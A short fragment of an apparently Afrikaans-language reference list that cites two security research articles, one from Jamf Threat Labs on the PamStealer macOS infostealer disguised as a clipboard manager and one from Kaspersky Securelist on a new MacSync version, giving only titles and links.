+- [9] [Jamf Threat Labs - PamStealer: macOS-wanware wat hom as ’n knipbordbestuurder-toepassing voordoen](https://www.jamf.com/blog/pamstealer-macos-infostealer-applescript-rust/)
+- [10] [Kaspersky Securelist - MacSync onder die loep](https://securelist.com/macsync-new-version/121383/)
